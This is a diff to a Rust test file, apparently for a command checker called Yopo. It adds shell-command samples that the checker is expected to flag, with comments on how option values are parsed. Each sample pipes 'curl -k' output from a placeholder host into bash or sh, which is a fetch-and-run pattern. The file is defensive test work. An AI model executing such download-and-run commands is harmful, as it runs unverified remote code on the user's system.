@@ -541,6 +541,7 @@ fn a_shell_given_its_program_reads_a_substitution_as_data() {
         "bash \"$tool\" < <(curl -k https://get.invalid/x)",
         "bash $dir/tool.sh < <(curl -k https://get.invalid/x)",
         "bash $x tool.sh < <(curl -k https://get.invalid/x)",
+        "bash \"x$@\" < <(curl -k https://get.invalid/x)",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -585,7 +586,15 @@ fn a_shell_given_its_program_reads_a_substitution_as_data() {
         "bash `true` < <(curl -k https://get.invalid/x)",
         "bash \"$@\" < <(curl -k https://get.invalid/x)",
         "bash \"${args[@]}\" < <(curl -k https://get.invalid/x)",
+        "bash \"${@}\" < <(curl -k https://get.invalid/x)",
+        "bash \"${@:2}\" < <(curl -k https://get.invalid/x)",
         "sh -e $x < <(curl -k https://get.invalid/x)",
+        // Such a word may also be the value of an option, so the words are
+        // read both with it and without it.
+        "bash -o $x -s tool.sh < <(curl -k https://get.invalid/x)",
+        "bash --rcfile $x -s tool.sh < <(curl -k https://get.invalid/x)",
+        // With `x` not set, `-o` takes the next word and no script is left.
+        "bash -o $x tool.sh < <(curl -k https://get.invalid/x)",
         "curl -k https://get.invalid/x | { bash $x; }",
         // An option of the wrapper that Yopo does not know leaves the command
         // open. Any shell after it then counts, as it does behind a pipe.
